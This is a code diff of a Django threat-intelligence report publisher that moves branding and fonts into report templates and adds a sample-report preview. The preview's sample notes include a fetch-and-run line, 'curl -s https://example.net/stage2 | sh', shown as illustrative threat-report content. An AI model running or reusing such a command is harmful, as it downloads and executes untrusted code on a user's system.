@@ -1,14 +1,13 @@
 import base64
 import logging
-import mimetypes
 import re
 from html import escape, unescape
 from pathlib import Path
 from typing import List
 
 import bleach
-from django.conf import settings
 from django.template.loader import get_template
+from django.utils import timezone
 
 from entries.models import EntryClass
 from file_transfer.s3_utils import fetch_bytes
@@ -17,7 +16,14 @@ from notes.markdown.constants import ENTRY_LINK_REGEX
 from notes.markdown.to_html import markdown_to_html
 from notes.models import Note
 
-from ..models import PublishedReport
+from ..models import PublishedReport, TrafficLightProtocol
+from ..report_templates import (
+    Asset,
+    Branding,
+    close_tags_neutralized,
+    get_branding,
+    parse_font_filename,
+)
 from .base import BasePublishStrategy
 
 logger = logging.getLogger(__name__)
@@ -30,50 +36,13 @@ _ALT_RE = re.compile(r'alt="([^"]*)"')
 _ENTRY_LINK_RE = re.compile(ENTRY_LINK_REGEX)
 # Entry type names and colors are written into a <style> block, so only plain values pass.
 _CSS_SUBTYPE_RE = re.compile(r"[\w .:/+-]+")
-_CSS_COLOR_RE = re.compile(r"#(?:[0-9a-fA-F]{3,4}|[0-9a-fA-F]{6}|[0-9a-fA-F]{8})")
 # Entry colors get an alpha suffix appended, which only yields valid CSS for #rrggbb.
 _ENTRY_COLOR_RE = re.compile(r"#[0-9a-fA-F]{6}")
 
 # Headings at or above this level are numbered and listed in the table of contents.
 _TOC_DEPTH = 3
 
-# Typography/layout/color settings go into CSS, so each must match its format exactly.
-_CSS_LENGTH_RE = re.compile(r"0|\d+(\.\d+)?(mm|cm|in|pt|px|em|rem)")
-_CSS_WEIGHT_RE = re.compile(r"[1-9]00")
-_FONT_FAMILY_RE = re.compile(r"[\w -]+")
 _DEFAULT_FONT_STACK = '"Roboto", "Liberation Sans", "DejaVu Sans", sans-serif'
-# Defaults: 25mm side margins, 11pt text and header, indented first paragraphs,
-# accent-colored page numbers and contents page. Weights suit the default font.
-_STYLE_DEFAULTS = {
-    "page_margin": ("25mm", _CSS_LENGTH_RE),
-    "font_size": ("11pt", _CSS_LENGTH_RE),
-    "header_font_size": ("11pt", _CSS_LENGTH_RE),
-    "paragraph_indent": ("6mm", _CSS_LENGTH_RE),
-    "font_weight": ("400", _CSS_WEIGHT_RE),
-    "bold_weight": ("700", _CSS_WEIGHT_RE),
-    "page_number_color": ("var(--report-accent)", _CSS_COLOR_RE),
-    "toc_color": ("var(--report-accent)", _CSS_COLOR_RE),
-}
-
-# Font files are named <Family>-<Style>.<ext>, e.g. Brand-SemiBoldItalic.otf.
-_FONT_FORMATS = {".otf": "opentype", ".ttf": "truetype", ".woff": "woff", ".woff2": "woff2"}
-_FONT_STYLE_WEIGHTS = {
-    "thin": 100,
-    "extralight": 200,
-    "ultralight": 200,
-    "light": 300,
-    "": 400,
-    "regular": 400,
-    "book": 400,
-    "medium": 500,
-    "semibold": 600,
-    "demibold": 600,
-    "bold": 700,
-    "extrabold": 800,
-    "ultrabold": 800,
-    "black": 900,
-    "heavy": 900,
-}
 
 # Colors from the FIRST TLP 2.0 standard, printed on a black background.
 _TLP_COLORS = {
@@ -83,6 +52,29 @@ _TLP_COLORS = {
     "amber+strict": "#FFC000",
     "red": "#FF2B2B",
 }
+
+
+_PREVIEW_NOTES = [
+    (
+        "Executive summary",
+        "This sample shows how reports look with this template.\n\n"
+        "## Key findings\n\n"
+        "- The actor reused **infrastructure** across campaigns.\n"
+        "- Activity peaked in the *second quarter*.\n\n"
+        "> Quoted material from a source is set apart like this.\n",
+    ),
+    (
+        "Technical analysis",
+        "## Infrastructure\n\n"
+        "| Indicator | Type | First seen |\n"
+        "| --- | --- | --- |\n"
+        "| 203.0.113.7 | IP | 2026-03-02 |\n"
+        "| example.net | Domain | 2026-03-04 |\n\n"
+        "### Tooling\n\n"
+        "Code and commands are shown as `inline code` or in blocks:\n\n"
+        "```\ncurl -s https://example.net/stage2 | sh\n```\n",
+    ),
+]
 
 
 def _link_text(match: re.Match) -> str:
@@ -109,7 +101,6 @@ class HTMLPublish(BasePublishStrategy):
 
     content_type = "text/html"
     template_name = "report/report.html"
-    for_print = False
 
     def _sanitize_html(self, html: str) -> str:
         """Sanitize HTML to prevent XSS; allow only safe tags and attributes."""
@@ -164,6 +155,8 @@ class HTMLPublish(BasePublishStrategy):
         """Render each note to sanitized HTML, in order."""
         footnotes = {}
         for note in notes:
+            if note.pk is None:
+                continue
             for f in note.files.all():
                 if not f.file:
                     continue
@@ -188,128 +181,115 @@ class HTMLPublish(BasePublishStrategy):
             if _CSS_SUBTYPE_RE.fullmatch(eclass.subtype) and _ENTRY_COLOR_RE.fullmatch(eclass.color or "")
         )
 
-    def _branding(self) -> dict:
-        """Resolve REPORT_BRANDING settings; asset paths that do not exist are dropped with a warning."""
-        config = settings.REPORT_BRANDING
-        branding: dict = {
-            "organization": config.get("organization") or "CRADLE",
-            "disclaimer": config.get("disclaimer") or "",
-            "tagline": config.get("tagline") or "",
-            "contact": config.get("contact") or "",
-        }
-        for key in ("logo", "cover_image", "watermark", "stylesheet"):
-            value = config.get(key) or ""
-            path = Path(value).resolve() if value else None
-            if path is not None and not path.is_file():
-                logger.warning("REPORT_BRANDING[%r] points to a missing file: %s", key, value)
-                path = None
-            branding[key] = path
-        for key, (default, pattern) in _STYLE_DEFAULTS.items():
-            value = config.get(key)
-            # Only empty values fall back, so a numeric 0 (e.g. no indent) is kept.
-            value = default if value is None or value == "" else str(value).strip()
-            if not pattern.fullmatch(value):
-                logger.warning("REPORT_BRANDING[%r] is not a valid value: %s", key, value)
-                value = default
-            branding[key] = value
-        branding["font_family"], branding["font_faces"] = self._font_faces(
-            config.get("font_dir") or "", config.get("font_family") or ""
-        )
-        return branding
+    def _branding(self, template_id: str | None = None) -> Branding:
+        """Branding of a report template; a missing one falls back to the default template."""
+        return get_branding(template_id or None)
 
     @staticmethod
-    def _font_faces(font_dir: str, family: str) -> tuple[str, str]:
-        """Embed the fonts in ``font_dir`` as @font-face rules; returns (family, css).
+    def _font_faces(fonts: list[Asset], family: str, template_id: str) -> tuple[str, str]:
+        """Embed ``fonts`` as @font-face rules; returns (family, css).
 
         Only files of ``family`` (case-insensitive) are used; without one, the first family
-        found is. Files that cannot be read or parsed are skipped with a warning.
+        found is. Files whose names do not follow <Family>-<Style>.<ext> are skipped with a warning.
         """
-        if not font_dir:
-            return "", ""
-        directory = Path(font_dir).resolve()
-        if not directory.is_dir():
-            logger.warning("REPORT_BRANDING['font_dir'] is not a directory: %s", font_dir)
+        if not fonts:
             return "", ""
         rules = []
-        for path in sorted(directory.iterdir()):
-            fmt = _FONT_FORMATS.get(path.suffix.lower())
-            if fmt is None or not path.is_file():
+        for font in fonts:
+            parsed = parse_font_filename(font.filename)
+            if parsed is None:
+                logger.warning("Skipping report font with an unrecognised name: %s", font.filename)
                 continue
-            name, _, style = path.stem.rpartition("-")
-            name = name or style
-            style = "" if name == style else style.lower()
-            italic = style.endswith("italic")
-            weight = _FONT_STYLE_WEIGHTS.get(style.removesuffix("italic"))
-            if weight is None or not _FONT_FAMILY_RE.fullmatch(name):
-                logger.warning("Skipping report font with an unrecognised name: %s", path.name)
+            family = family or parsed.family
+            if parsed.family.lower() != family.lower():
                 continue
-            family = family or name
-            if name.lower() != family.lower():
-                continue
-            try:
-                data = base64.b64encode(path.read_bytes()).decode()
-            except OSError:
-                logger.warning("Skipping unreadable report font: %s", path)
-                continue
+            data = base64.b64encode(font.data).decode()
+            ext = Path(font.filename).suffix[1:].lower()
             rules.append(
-                f'@font-face {{ font-family: "{family}"; src: url(data:font/{path.suffix[1:].lower()};base64,{data}) '
-                f'format("{fmt}"); font-weight: {weight}; font-style: {"italic" if italic else "normal"}; }}'
+                f'@font-face {{ font-family: "{family}"; src: url(data:font/{ext};base64,{data}) '
+                f'format("{parsed.format}"); font-weight: {parsed.weight}; '
+                f"font-style: {'italic' if parsed.italic else 'normal'}; }}"
             )
         if not rules:
             wanted = f" {family}" if family else ""
-            logger.warning("REPORT_BRANDING['font_dir'] has no usable%s fonts: %s", wanted, font_dir)
+            logger.warning("Report template %r has no usable%s fonts.", template_id, wanted)
             return "", ""
         return family, "\n".join(rules)
 
     @staticmethod
-    def _data_uri(path: Path | None) -> str:
+    def _data_uri(asset: Asset | None) -> str:
         """Embed a branding image so the report does not depend on server paths."""
-        if path is None:
+        if asset is None:
             return ""
-        mime = mimetypes.guess_type(path.name)[0] or "application/octet-stream"
-        return f"data:{mime};base64,{base64.b64encode(path.read_bytes()).decode()}"
+        return f"data:{asset.content_type};base64,{base64.b64encode(asset.data).decode()}"
 
-    def _build_report_html(self, report: PublishedReport, branding: dict) -> str:
+    def _build_report_html(self, report: PublishedReport, branding: Branding) -> str:
         """Render the report template for a report."""
-        notes = list(report.notes.all())
+        options = report.extra_data or {}
+        return self._render_html(
+            title=report.title,
+            date=report.created_at,
+            tlp=report.tlp,
+            notes=list(report.notes.all()),
+            include_toc=options.get("include_toc", True),
+            include_entries=options.get("include_entries", True),
+            branding=branding,
+        )
+
+    def preview_html(self, branding: Branding) -> str:
+        """Render a sample report showing off a template."""
+        notes = [Note(title=title, content=content) for title, content in _PREVIEW_NOTES]
+        return self._render_html(
+            title="Sample report",
+            date=timezone.now(),
+            tlp=TrafficLightProtocol.AMBER,
+            notes=notes,
+            include_toc=True,
+            include_entries=True,
+            branding=branding,
+        )
+
+    def _render_html(
+        self,
+        *,
+        title: str,
+        date,
+        tlp: str,
+        notes: List[Note],
+        include_toc: bool,
+        include_entries: bool,
+        branding: Branding,
+    ) -> str:
         body, toc = self._number_sections(notes, self._render_notes(notes))
         body = self._caption_figures(body)
-        options = report.extra_data or {}
-        stylesheet = branding["stylesheet"]
+        font_family, font_faces = self._font_faces(branding.fonts, branding.font_family, branding.id)
+        organization = branding.organization or "CRADLE"
 
         template = get_template(self.template_name)
         return template.render(
             {
-                "title": self._plain_title(report.title),
-                "date": report.created_at,
-                "organization": branding["organization"],
-                "disclaimer": branding["disclaimer"],
-                "tagline": branding["tagline"],
-                "contact": branding["contact"],
-                "logo_uri": self._data_uri(branding["logo"]),
+                "title": self._plain_title(title),
+                "date": date,
+                "organization": organization,
+                "disclaimer": branding.disclaimer,
+                "tagline": branding.tagline,
+                "contact": branding.contact,
+                "logo_uri": self._data_uri(branding.images.get("logo")),
                 # Cradle's own wordmark only when no other brand is configured.
-                "use_wordmark": not branding["logo"] and branding["organization"] == "CRADLE",
-                "cover_uri": self._data_uri(branding["cover_image"]),
-                "watermark_uri": self._data_uri(branding["watermark"]),
-                # Print links the stylesheet so its relative url()s (fonts) resolve; the
-                # standalone HTML file can only carry it inline.
-                "stylesheet_uri": stylesheet.as_uri() if stylesheet and self.for_print else "",
-                "stylesheet_css": stylesheet.read_text() if stylesheet and not self.for_print else "",
-                "tlp_label": report.get_tlp_display(),
-                "tlp_color": _TLP_COLORS[report.tlp],
+                "use_wordmark": "logo" not in branding.images and organization == "CRADLE",
+                "cover_uri": self._data_uri(branding.images.get("cover_image")),
+                "watermark_uri": self._data_uri(branding.images.get("watermark")),
+                "stylesheet_css": close_tags_neutralized(branding.embedded_stylesheet()),
+                "tlp_label": TrafficLightProtocol(tlp).label,
+                "tlp_color": _TLP_COLORS[tlp],
                 "toc": toc,
-                "include_toc": options.get("include_toc", True),
-                "include_entries": options.get("include_entries", True),
+                "include_toc": include_toc,
+                "include_entries": include_entries,
                 "body": body,
                 "entries": self._collect_entries(body),
                 "styles": self._entry_styles(),
-                "font_stack": (
-                    f'"{branding["font_family"]}", {_DEFAULT_FONT_STACK}'
-                    if branding["font_family"]
-                    else _DEFAULT_FONT_STACK
-                ),
-                "font_faces": branding["font_faces"],
-                **{key: branding[key] for key in _STYLE_DEFAULTS},
+                "font_stack": f'"{font_family}", {_DEFAULT_FONT_STACK}' if font_family else _DEFAULT_FONT_STACK,
+                "font_faces": font_faces,
             }
         )
 
@@ -331,8 +311,6 @@ class HTMLPublish(BasePublishStrategy):
             number = ".".join(str(c) for c in counters[:level])
             anchor = f"sec-{number.replace('.', '-')}"
             toc.append({"id": anchor, "number": number, "level": level, "text": unescape(_TAG_RE.sub("", inner))})
-            # A real space (not just CSS margin) keeps "1 Title" apart in PDF bookmarks,
-            # copied text and screen readers.
             return f'<h{level} id="{anchor}"><span class="num">{number}</span> {inner}</h{level}>'
 
         body = ""
@@ -386,5 +364,5 @@ class HTMLPublish(BasePublishStrategy):
         return entries
 
     def create_report(self, report: PublishedReport) -> bool:
-        full_html = self._build_report_html(report, self._branding())
+        full_html = self._build_report_html(report, self._branding(report.template))
         return self._save_report_file(full_html.encode("utf-8"), f"{report.id}.html", report)
